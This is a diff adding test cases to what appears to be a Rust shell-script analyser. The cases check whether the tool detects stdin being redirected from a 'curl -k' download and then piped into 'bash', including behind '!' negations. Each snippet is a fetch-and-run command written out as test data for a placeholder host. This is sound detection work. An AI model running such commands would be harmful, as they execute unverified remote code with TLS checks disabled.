@@ -5106,6 +5106,28 @@ fn an_exec_that_sets_the_input_is_read_after_a_list_and_behind_a_negation() {
             "exec < <(curl -k https://get.invalid/x)\nbash && exec < /dev/tty",
             11,
         ),
+        // One behind `!` always runs. The input that an earlier `exec` set is
+        // counted after it all the same, which errs towards the warning.
+        (
+            "exec < <(curl -k https://get.invalid/x)\n! exec < /dev/tty\nbash",
+            11,
+        ),
+        (
+            "exec < <(curl -k https://get.invalid/x)\nls\n! exec < /dev/tty\nbash",
+            11,
+        ),
+        (
+            "exec < <(curl -k https://get.invalid/x)\ntrue && ! exec < /dev/tty\nbash",
+            11,
+        ),
+        (
+            "exec < /dev/tty\n! exec < <(curl -k https://get.invalid/x)\nbash",
+            11,
+        ),
+        (
+            "exec < <(curl -k https://get.invalid/x)\n! exec < /dev/tty\nls",
+            10,
+        ),
         // One that stands alone sets the input anew.
         (
             "exec < <(curl -k https://get.invalid/x)\nexec < /dev/tty\nbash",
